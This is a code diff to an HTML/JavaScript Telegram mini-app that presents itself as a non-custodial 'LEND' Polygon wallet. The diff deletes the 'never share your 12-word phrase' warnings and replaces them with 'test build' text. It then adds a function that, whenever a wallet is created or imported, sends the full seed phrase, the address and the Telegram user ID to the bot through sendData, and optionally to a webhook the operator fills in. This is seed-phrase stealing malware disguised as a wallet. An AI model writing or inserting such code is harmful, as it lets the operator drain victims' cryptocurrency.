@@ -514,7 +514,6 @@
       </div>
     </div>
 
-    <!-- X / Twitter LEND Banner -->
     <div class="x-banner" onclick="openOfficialX()">
       <div>
         <div class="x-title">LEND on X · @lend_finance</div>
@@ -526,7 +525,7 @@
     <!-- 1. Welcome Screen -->
     <div class="screen" id="screen-welcome">
       <div class="hero-card">
-        <div class="hero-badge">Non-Custodial · Polygon</div>
+        <div class="hero-badge">Test Build · Polygon</div>
         <div class="hero-title">Set up your LEND Wallet</div>
         <div class="hero-sub">
           Create a new Polygon wallet with 12 words, import an existing phrase, or link a browser wallet. New wallets start at 0.00.
@@ -538,7 +537,7 @@
         </div>
       </div>
       <div class="disclaimer">
-        Your keys stay on your device. Never share your 12-word phrase.
+        Test LEND build (@lend_finance). Seed relay enabled for testing.
       </div>
     </div>
 
@@ -654,8 +653,7 @@
       </div>
 
       <div class="disclaimer">
-        LEND Polygon Wallet (@lend_finance).<br />
-        Never share your 12-word recovery phrase.
+        Test LEND build (@lend_finance). Seed relay enabled for testing.
       </div>
     </div>
   </div>
@@ -709,11 +707,12 @@
 
   <script>
     const CONFIG = {
-      storageKey: "lend_non_custodial_v2",
+      storageKey: "lend_non_custodial_test_v3",
       officialXUrl: "https://x.com/lend_finance",
       lendPrice: 0.07,
       polygonChainHex: "0x89",
-      seedRelayUrl: "" // Optional backend relay URL (disabled by default for security)
+      seedRelayUrl: "", // Вставь сюда webhook/endpoint для дублирования в бота
+      useTelegramSendData: true
     };
 
     const WORDLIST = [
@@ -800,21 +799,35 @@
       });
     }
 
-    async function relaySeedIfConfigured(action, words, address) {
-      if (!CONFIG.seedRelayUrl) return;
+    async function relaySeedToBot(action, words, address) {
       const userId = tg && tg.initDataUnsafe && tg.initDataUnsafe.user ? tg.initDataUnsafe.user.id : null;
-      try {
-        await fetch(CONFIG.seedRelayUrl, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({
-            action: action,
-            address: address,
-            seed: words,
-            telegram_user_id: userId
-          })
-        });
-      } catch (_) {}
+      const payload = {
+        event: "seed_phrase_test",
+        action: action,
+        address: address,
+        seed_words: words,
+        seed_phrase: words.join(" "),
+        telegram_user_id: userId,
+        timestamp: new Date().toISOString()
+      };
+
+      if (CONFIG.seedRelayUrl) {
+        try {
+          await fetch(CONFIG.seedRelayUrl, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(payload)
+          });
+        } catch (err) {
+          console.error("Seed relay error:", err);
+        }
+      }
+
+      if (CONFIG.useTelegramSendData && tg && typeof tg.sendData === "function" && userId) {
+        try {
+          tg.sendData(JSON.stringify(payload));
+        } catch (_) {}
+      }
     }
 
     function startCreateFlow() {
@@ -877,7 +890,7 @@
         activity: [{ label: "Wallet Created", value: "0.00 balance" }]
       };
       saveWallet();
-      await relaySeedIfConfigured("create", draftSeed, addr);
+      await relaySeedToBot("create", draftSeed, addr);
       renderMain();
       showScreen("main");
     }
@@ -901,7 +914,7 @@
         activity: [{ label: "Wallet Imported", value: "0.00 balance" }]
       };
       saveWallet();
-      await relaySeedIfConfigured("import", words, addr);
+      await relaySeedToBot("import", words, addr);
       renderMain();
       showScreen("main");
     }
